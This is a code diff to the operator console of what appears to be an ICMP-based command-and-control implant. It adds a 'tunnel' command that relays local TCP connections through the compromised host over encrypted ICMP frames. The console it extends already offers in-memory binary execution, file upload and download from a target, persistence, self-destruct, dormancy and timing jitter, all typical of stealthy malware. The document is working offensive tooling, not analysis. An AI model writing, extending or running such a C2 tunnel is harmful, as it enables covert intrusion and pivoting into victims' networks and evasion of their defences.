@@ -66,6 +66,9 @@ VERB_CMD_KILL     = ord('K')
 VERB_CMD_HELLO    = ord('H')
 VERB_CMD_ACTIVATE = ord('A')
 VERB_CMD_MEMEXEC  = ord('M')
+VERB_CMD_TUNNEL   = ord('T')
+VERB_CMD_FORWARD  = ord('F')
+VERB_CMD_TCLOSE   = ord('C')
 
 VERB_RPL_ACK  = 0x80
 VERB_RPL_DATA = 0x81
@@ -597,6 +600,80 @@ class Console:
         else:
             _ok("Executed (no output)")
 
+    def do_tunnel(self, dest: str, local_port: int) -> None:
+        if self.mode != "fast":
+            _err("Tunnel requires fast mode"); return
+        if not self.send_chunks(dest.encode()):
+            _err("Send destination failed"); return
+        if not self.send_cmd(VERB_CMD_TUNNEL):
+            _err("Tunnel open failed"); return
+
+        srv = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+        srv.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
+        try:
+            srv.bind(('127.0.0.1', local_port))
+        except OSError as e:
+            _err(f"Bind failed: {e}"); return
+        srv.listen(1)
+        srv.settimeout(60)
+        _ok(f"Tunnel open: 127.0.0.1:{local_port} -> {dest}")
+        _info("Waiting for TCP client... (Ctrl+C to close)")
+
+        conn = None
+        try:
+            conn, addr = srv.accept()
+            _ok(f"Client {addr[0]}:{addr[1]}")
+            conn.setblocking(False)
+
+            idle = 0
+            while True:
+                to_send = b''
+                try:
+                    to_send = conn.recv(FRAME_DATA_MAX)
+                    if to_send == b'':
+                        break
+                except BlockingIOError:
+                    pass
+
+                payload = self._encrypt(build_frame(VERB_CMD_FORWARD, to_send))
+                reply = self._fast_send_recv(payload, timeout=3.0)
+                self.seq += 1
+                if reply is None:
+                    _err("No reply"); break
+                pt = self._decrypt(reply)
+                if pt is None:
+                    _err("Decrypt failed"); break
+                verb, dlen = pt[0], min(pt[1], FRAME_DATA_MAX) if len(pt) > 1 else (pt[0], 0)
+                if verb == VERB_RPL_DATA and dlen > 0:
+                    conn.sendall(pt[2:2 + dlen])
+                    idle = 0
+                elif verb == VERB_RPL_EOF:
+                    break
+                elif verb == VERB_RPL_ERR:
+                    _err("Tunnel error"); break
+                else:
+                    idle += 1
+                    if idle > 120:
+                        _info("Idle timeout"); break
+                self._jitter()
+
+        except socket.timeout:
+            _info("No client connected (timeout)")
+        except KeyboardInterrupt:
+            pass
+        finally:
+            try:
+                p = self._encrypt(build_frame(VERB_CMD_TCLOSE))
+                self._fast_send_recv(p)
+                self.seq += 1
+            except Exception:
+                pass
+            if conn:
+                try: conn.close()
+                except Exception: pass
+            srv.close()
+            _info("Tunnel closed")
+
     # ── Status line ──
 
     def _status(self) -> str:
@@ -617,8 +694,8 @@ class Console:
 
         try:
             import readline
-            CMDS = ['upload', 'download', 'memexec', 'sleep', 'wake', 'exit',
-                     'quit', 'help', 'sysinfo', 'selfdestruct', 'persist']
+            CMDS = ['upload', 'download', 'memexec', 'tunnel', 'sleep', 'wake',
+                     'exit', 'quit', 'help', 'sysinfo', 'selfdestruct', 'persist']
             def _completer(text, state):
                 matches = [c + ' ' for c in CMDS if c.startswith(text)]
                 return matches[state] if state < len(matches) else None
@@ -676,6 +753,15 @@ class Console:
                     print("  Usage: memexec <local_binary>")
                 else:
                     self.do_memexec(parts[1])
+            elif cmd.startswith("tunnel "):
+                parts = cmd.split()
+                if len(parts) != 3:
+                    print("  Usage: tunnel <host:port> <local_port>")
+                else:
+                    try:
+                        self.do_tunnel(parts[1], int(parts[2]))
+                    except ValueError:
+                        _err("Invalid port")
             elif cmd == "help":
                 print(f"  {C.B}Shell{C.R}")
                 print(f"    {C.CYN}<command>{C.R}                  Execute shell command")
@@ -684,6 +770,7 @@ class Console:
                 print(f"    {C.CYN}upload <local> <remote>{C.R}   Upload file to target")
                 print(f"    {C.CYN}download <remote> <local>{C.R} Download file from target")
                 print(f"    {C.CYN}memexec <local_binary>{C.R}    Execute binary in-memory (no disk)")
+                print(f"    {C.CYN}tunnel <h:p> <lport>{C.R}     TCP relay via ICMP (fast mode)")
                 print(f"  {C.B}Control{C.R}")
                 print(f"    {C.CYN}sleep{C.R} / {C.CYN}wake{C.R}             Dormant mode toggle")
                 print(f"    {C.CYN}persist on{C.R} / {C.CYN}off{C.R}         Check/remove persistence")
